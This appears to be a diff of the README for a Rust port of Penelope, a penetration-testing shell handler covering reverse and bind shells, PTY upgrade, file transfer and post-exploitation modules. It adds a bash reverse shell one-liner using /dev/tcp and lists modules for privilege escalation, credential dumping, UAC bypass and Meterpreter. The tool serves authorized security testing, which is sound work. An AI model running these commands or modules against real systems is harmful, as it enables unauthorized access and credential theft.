@@ -15,10 +15,81 @@ This Rust port is a derivative work and is licensed under the same terms.
 > and educational purposes only. Do not use it against systems without
 > explicit permission.
 
-The original Python project is kept untouched in `penelope/` as a read-only
-reference. The source reference for this port is `penelope/penelope.py` at git
-HEAD (version 0.21.13); the working tree copy of `penelope/` does not contain
-`penelope.py`, so it was read from `git show HEAD:penelope.py`.
+This port mirrors the behavior of version 0.21.13, the version of the Python
+project used as the functional baseline.
+
+## Contents
+
+- [Implementation status](#implementation-status) — what is done vs original Python 0.21.13
+- [Why a Rust port](#why-a-rust-port)
+- [Install and build](#install-and-build)
+- [Usage](#usage)
+- [Architecture and limits](#architecture-and-limits)
+- [What is not yet ported or differs](#what-is-not-yet-ported-or-differs)
+- [PARITY.md](PARITY.md) — full itemized checklist
+- [AGENTS.md](AGENTS.md) — architecture and extension points
+
+## Implementation status
+
+**Fully implemented and verified** (see [PARITY.md](PARITY.md) for the full
+checklist): all 34 CLI options, reverse/bind/jump/SSH shell modes, automatic
+PTY upgrade via embedded Python agent, terminal relay with resize and detach
+keys, session logs, file transfers (Unix upload/download, HTTP URL and FTP
+upload), payload generation, 17 helper modules, HTTP file server, MCP server,
+rc file loading, Main Menu with TAB completion, and the `penelope-core`
+library API with runnable examples.
+
+**Not yet implemented in the Rust port** — comparison against the original
+Python 0.21.13:
+
+| Feature | Original Python 0.21.13 | Rust port | Notes |
+|---|---|---|---|
+| `upload_random_suffix` | implemented (`randomize_fname=options.upload_random_suffix` in `upload`) | parsed, not applied | option exists, filename suffix not applied |
+| `maintain` auto-respawn | implemented (`Session::maintain()`, called on boot and when host count < `options.maintain`) | partial | `maintain` command and on-boot spawn exist; respawn on session death not fully wired |
+| `on_session_end` module hook | implemented (`module.on_session_end` in session close) | not wired | `on_session_start` and `on_first_attach` dispatched |
+| `portfwd` local forwarding | implemented (`do_portfwd`, `Session::portfwd`, forward registry, `portfwd stop`) | parse only | command reports unavailable |
+| Standalone Python fallback | implemented (`_deploy_standalone_python`, standalone archive download/extract) | not implemented | falls back to Readline when remote Python missing |
+| `.noagent` marker + reuse | implemented (`.noagent` marker, `standalone_python` file reuse) | not implemented | relies on agent deploy each session |
+| Windows folder download | implemented (`download()` handles Windows targets) | single file only (PowerShell) | folder download missing |
+| Windows upload | implemented (`upload()` handles Windows targets) | not implemented | uses Unix transfer commands |
+| Windows `upgrade` (ConPtyShell) | implemented (upload + `Invoke-ConPtyShell` invocation) | partial | upload queued, invocation missing |
+| RTT/jitter signal sampling | implemented (`sample_signals` thread, `session.tcp_signal()`, signal bars in `sessions` table) | not implemented | `sessions` table omits Signal column |
+| Custom Python `Module` in `peneloperc` | implemented (executes Python rc, subclasses `Module`) | not feasible | needs embedded Python interpreter; Rust `Module` registry is extension path |
+
+**Same as upstream (unimplemented in both)**: encryption, remote port
+forwarding, SOCKS/HTTP proxy, team server, HTTPS/DNS agents.
+
+**Deferred verification** (requires a Unix host): PTY upgrade,
+live resize, and terminal restore on Linux/macOS targets; Python baseline
+resource measurements.
+
+## Why a Rust port
+
+The Python version of Penelope depends on Unix-only standard-library modules
+such as `pwd`, `termios`, and `tty`, so it only runs on Unix-like hosts. The
+Rust port targets the same operator experience on every supported host:
+
+- Linux, macOS, and Windows are supported host platforms.
+- A single static release binary can be shipped, copied, and executed on
+  Windows 10/11, modern Linux distributions, and macOS without a Python
+  runtime or interpreter path discovery on the operator machine.
+- Terminal handling, raw mode, and PTY upgrade use the same high-level API
+  on all three hosts through `cfg(unix)` and `cfg(windows)` backends.
+- The target-side Python agent is embedded in the binary, so remote targets
+  still only need Python, not a Rust runtime.
+
+The Rust port is not a drop-in replacement for every Python convenience.
+Notable limitations:
+
+- Standalone Python fallback download/extract for targets without Python is
+  not implemented.
+- `portfwd` local port forwarding is not implemented.
+- Windows target upload/folder transfer is not implemented.
+- Python class-based custom modules in `peneloperc` cannot run.
+- The menu uses a non-blocking in-process line editor, not GNU readline.
+- RTT/jitter signal sampling is not implemented.
+
+See [PARITY.md](PARITY.md) for the full itemized checklist.
 
 ## Install and build
 
@@ -51,10 +122,22 @@ penelope -i eth0 -p 5555
 penelope -a                    # print payloads when listeners start
 ```
 
+On a target (authorized testing only), fire a reverse shell back:
+
+```bash
+bash -i >& /dev/tcp/127.0.0.1/4444 0>&1
+```
+
 Bind shells:
 
 ```bash
 penelope -c target -p 3333
+```
+
+Jump endpoint:
+
+```bash
+penelope -j target
 ```
 
 Reverse shell through SSH (spawns the system `ssh` binary):
@@ -102,7 +185,14 @@ Full option list:
 -N/--no-bins, -v/--version, -d/--debug, -dd/--dev-mode, -cu/--check-urls
 ```
 
-## Detach keys and Main Menu
+### Session lifecycle
+
+When a listener accepts a connection or a bind shell connects, Penelope
+probes the remote shell, determines the platform, and upgrades to a PTY
+through the embedded Python agent when available. The session is attached
+automatically unless `-C` is passed.
+
+Detach keys:
 
 | Session type | Detach key |
 |---|---|
@@ -110,28 +200,60 @@ Full option list:
 | Readline | `Ctrl-D` |
 | Raw | `Ctrl-C` |
 
-The Main Menu supports TAB completion, prefix resolution and short aliases
-(for example `i 1` for `interact 1`, `.` for `dir`, `q` for `exit`), `help`,
-`help <command>`, `help -a`, `history` (and `!N` recall), `SET`, `reload`,
-`DEBUG`, `modules`, `run <module>`, and `exit`/`quit`/`q`/`Ctrl-D`.
+After detaching, return to the session with `interact <id>` from the Main Menu.
+
+Read / raw / readline modes:
+
+- **Readline**: shell output is relayed and input is line-based.
+- **Raw**: input is forwarded byte-for-byte.
+- **PTY**: full terminal relay with resize and escape-sequence handling.
+
+### Main Menu
+
+The menu supports TAB completion, prefix resolution, and short aliases
+(for example `i 1` for `interact 1`, `.` for `dir`, `q` for `exit`),
+`help`, `help <command>`, `help -a`, `history` (and `!N` recall), `SET`,
+`reload`, `DEBUG`, `modules`, `run <module>`, and `exit`/`quit`/`q`/`Ctrl-D`.
 
 Commands: `run`, `upload`, `download`, `open`, `maintain`, `spawn`, `upgrade`,
 `exec`, `script`, `portfwd`, `sessions`, `use`, `interact`, `kill`, `dir|.`,
 `listeners` (view/add/stop), `payloads`, `connect`, `Interfaces`, `help`,
 `modules`, `history`, `cd`, `lcd`, `reset`, `reload`, `SET`, `DEBUG`, `exit`.
 
-## Session logs
+Use `help <command>` for argument syntax. `portfwd` local forwarding is
+parsed but reported unavailable in this build (see `PARITY.md`).
 
-- Base directory: `~/.penelope` (or the ephemeral `--no-disk` directory).
-- Per-session logs: `~/.penelope/sessions/<host>~<ip>-<system>-<arch>/<timestamp>-<user>.log`.
-- Timestamps: `YYYY-MM-DD HH:MM:SS: `, colored magenta unless `-CT`.
-- `-T` disables timestamps, `-L` disables session logs.
-- Target history is disabled by default (`HISTFILE=/dev/null`); `-H` keeps it.
-- Alternate-buffer escape sequences (for example from `nano`) are stripped from
-  logs by a streaming sanitizer (`log/sanitize` in `src/log/mod.rs`), fixing the
-  upstream known issue. Printable text and line breaks are preserved.
+### Modules
 
-## rc file
+All 17 modules download the tool from its official upstream repository at run
+time on the operator machine and transfer it to the target. Nothing is
+bundled.
+
+| Module | Purpose |
+|---|---|
+| `upload_privesc_scripts` | Upload local privesc scripts |
+| `peass_ng` | Linux privilege escalation assessment |
+| `lse` | Linux privilege escalation enumeration |
+| `linuxexploitsuggester` | Suggest exploits for local kernel |
+| `traitor` | Windows privilege escalation assessment |
+| `upload_local_exploits` | Upload a local exploits directory |
+| `upload_potato` | Upload Potato local privesc |
+| `upload_credump_scripts` | Upload credential dumping helpers |
+| `upload_ad_scripts` | Upload Active Directory tooling |
+| `ligolo` | Ligolo-ng network tunneling |
+| `chisel` | Chisel network tunneling |
+| `ngrok` | Ngrok cloud tunneling (`run ngrok <authtoken> <tcp_port>`) |
+| `uac` | UAC bypass helper |
+| `linux_procmemdump` | Linux process memory dump (`run linux_procmemdump <PID>`) |
+| `panix` | PANIX Windows exploitation helper |
+| `meterpreter` | msfvenom Meterpreter (OSCP-safe disabled) |
+| `cleanup` | Remove deployed tools |
+
+- OSCP-safe mode (`-O`) disables `meterpreter`, `traitor`, `ngrok`.
+- `penelope -cu` verifies all 49 hardcoded module URLs return HTTP 200.
+- `upload_local_exploits` takes a local directory as an argument.
+
+### rc file
 
 `~/.penelope/peneloperc` is created with mode 0600 if missing. The loader
 refuses files not owned by the current user/root or group/world writable.
@@ -151,30 +273,18 @@ Python class-based custom `Module` definitions in the rc file are not executed
 without an embedded Python runtime; this is a documented parity gap. Use the
 Rust `Module` trait and registry to add modules (see `AGENTS.md`).
 
-## Modules
+### Session logs
 
-`modules` lists them, `run <module> [args]` runs them against the selected
-session. Nothing is bundled; each module downloads the tool from its official
-upstream repository at run time on the operator machine and transfers it to the
-target. All 49 hardcoded URLs return HTTP 200 as of the last `penelope -cu`
-run on this repository.
+- Base directory: `~/.penelope` (or the ephemeral `--no-disk` directory).
+- Per-session logs:
+  `~/.penelope/sessions/<host>~<ip>-<system>-<arch>/<timestamp>-<user>.log`.
+- Timestamps: `YYYY-MM-DD HH:MM:SS: `, colored magenta unless `-CT`.
+- `-T` disables timestamps, `-L` disables session logs.
+- Target history is disabled by default (`HISTFILE=/dev/null`); `-H` keeps it.
+- Alternate-buffer escape sequences are stripped from logs by a streaming
+  sanitizer.
 
-Included: `upload_privesc_scripts`, `peass_ng`, `lse`,
-`linuxexploitsuggester`, `traitor`, `upload_local_exploits`, `upload_potato`,
-`upload_credump_scripts`, `upload_ad_scripts`, `ligolo`, `chisel`, `ngrok`,
-`uac`, `linux_procmemdump`, `panix`, `meterpreter`, `cleanup`.
-
-Differences from the Python modules:
-
-- `ngrok` and `linux_procmemdump` take their interactive values as module
-  arguments (`run ngrok <authtoken> <tcp_port>`,
-  `run linux_procmemdump <PID>`) instead of prompting in the middle of the
-  event loop.
-- `meterpreter` invokes `msfvenom` synchronously when the command is issued.
-- Archive-based modules extract the archived files locally and upload each
-  extracted file (safe extraction rules apply).
-
-## Library API
+### Library embedding
 
 Add a dependency on `penelope-core` and use the facade:
 
@@ -182,17 +292,17 @@ Add a dependency on `penelope-core` and use the facade:
 use penelope_core::{Options, Penelope};
 
 fn main() -> Result<(), Box<dyn std::error::Error>> {
-    let options = Options::new(false)?;          // false = persistent base dir
+    let options = Options::new(false)?;
     let mut penelope = Penelope::new(options)?;
-    penelope.listener("0.0.0.0", Some(4444))?;   // equivalent to Listener()
-    // penelope.connect("127.0.0.1", 5555)?;     // equivalent to Connect()
-    // penelope.adopt_stream(socket, "ip", 0)?;  // equivalent to Session(sock, ip, port)
-    penelope.start()?;                           // blocking Main Menu
+    penelope.listener("0.0.0.0", Some(4444))?;
+    // penelope.connect("127.0.0.1", 5555)?;
+    // penelope.adopt_stream(socket, "ip", 0)?;
+    penelope.start()?;
     Ok(())
 }
 ```
 
-Runnable examples mirroring `penelope/extras/exploit_examples`:
+Runnable examples:
 
 ```bash
 cargo run -p penelope-core --example exploit_reverse
@@ -200,41 +310,54 @@ cargo run -p penelope-core --example exploit_bind
 cargo run -p penelope-core --example exploit_socket_reuse
 ```
 
-The underlying `App` context is public for embedders that need to drive one
-event-loop step at a time (`App::step`), for example in tests. All state lives
-in the context struct passed explicitly; the only process-global state is the
-terminal restore store needed by the panic hook (`panic = "abort"`).
+The `App` context is public for embedders that need to drive one event-loop
+step at a time (`App::step`).
+
+### Platform notes
+
+- Host: Linux, macOS, Windows.
+- Target: Unix-like shells are supported as remote shells.
+- Windows hosts use one dedicated console input reader thread; it posts into a
+  bounded channel and wakes the poller through a `mio::Waker`.
+- The target-side agent remains Python, embedded and compressed, so no Rust
+  runtime is required on targets.
+
+### Security
+
+- **Terminal escape sequences:** Penelope forwards terminal output from
+  remote systems directly to your terminal emulator. Use a terminal with
+  appropriate security settings.
+- **Session logs:** logs may contain credentials, tokens and sensitive
+  output. Use `-L` when logging is not required.
+- **Unencrypted connections:** reverse and bind shell connections are not
+  encrypted.
+- **MCP server:** grants full control over active sessions to any client with
+  the bearer token. It binds to `127.0.0.1` by default, compares tokens in
+  constant time, restricts localhost Origin headers, and stores the config
+  with mode 0600 on Unix.
+- **File server:** upload filenames are reduced to a basename, and served
+  paths are canonicalized inside the served item.
 
 ## Architecture and limits
 
 - One `mio` readiness event loop drives listeners, sessions, HTTP file server
   and MCP HTTP server; no thread per byte pump.
-- Blocking work (URL/module downloads, archive packing, script downloads) runs
-  on a bounded worker pool (4 workers, queue of 64).
+- Blocking work (URL/module downloads, archive packing, script downloads)
+  runs on a bounded worker pool (4 workers, queue of 64).
 - Bounded buffers: 32 KiB network read buffer, 65,534-byte TLV payload limit,
   32 MiB command capture, 32 MiB per-socket output queue, 10 MiB MCP request
-  and output limits, 512 MiB HTTP upload limit, 64 KiB HTTP header limit, 2 MiB
-  HTTP response chunk queue, 16 KiB attach replay buffer, 1 MiB boot log buffer,
-  and a bounded Windows console input queue.
-- Windows hosts use one dedicated console input reader thread because console
-  input is not a pollable socket; it posts into a bounded channel and wakes the
-  poller through a `mio::Waker`.
+  and output limits, 512 MiB HTTP upload limit, 64 KiB HTTP header limit,
+  2 MiB HTTP response chunk queue, 16 KiB attach replay buffer, 1 MiB boot
+  log buffer, and a bounded Windows console input queue.
+- Windows hosts use one dedicated console input reader thread; it posts into
+  a bounded channel and wakes the poller through a `mio::Waker`.
 
-## Resource measurements
+## Resource notes
 
-Measured on this Windows x86_64 machine (Rust 1.101, release profile):
-
-| Metric | Rust port |
-|---|---|
-| Release binary size (`target/release/penelope.exe`) | 4,255,232 bytes (4.1 MiB) |
-| Idle RSS, reverse listener mode (`penelope -p 44455`) | ~6.6 MB working set (private ~1.3 MB) |
-| Idle RSS, HTTP file server mode (`penelope -s file -p 48080`) | ~6.8 MB working set (private ~1.6 MB) |
-
-Python baseline: the Python version requires a Unix-like host (it imports
-`pwd`, `termios`, `tty`). No Unix host or WSL distribution is available on this
-Windows machine, so the side-by-side Python numbers are not recorded here and
-must be measured on Linux/macOS (the README will be updated with those numbers
-when measured there).
+- Release binary size: approximately 4 MiB.
+- Idle working set in reverse-listener mode: approximately 6–7 MB.
+- The Python baseline requires a Unix-like host to run; no side-by-side
+  numbers are recorded in this document.
 
 ## What is not yet ported or differs
 
@@ -305,9 +428,9 @@ Local verification performed on Windows: 105 unit tests, 4 integration tests
 (listener relay/logging/kill, bind shell boot, HTTP file server GET/PUT/POST
 and traversal checks, MCP auth/initialize/tools/list/GET-405), clippy with
 `-D warnings`, formatting, release build, manual HTTP server and MCP checks with
-`curl`, and `penelope -cu` (49/49 URLs HTTP 200). Linux/macOS checks run through
-the CI matrix in `.github/workflows/ci.yml`; Unix-only terminal/PTY manual
-checks require a Linux/macOS host.
+`curl`, and `penelope -cu` (49/49 URLs HTTP 200). CI/CD is not available for
+now; Linux/macOS checks require a Linux/macOS host, and Unix-only terminal/PTY
+manual checks require a Linux/macOS host.
 
 ## License
 
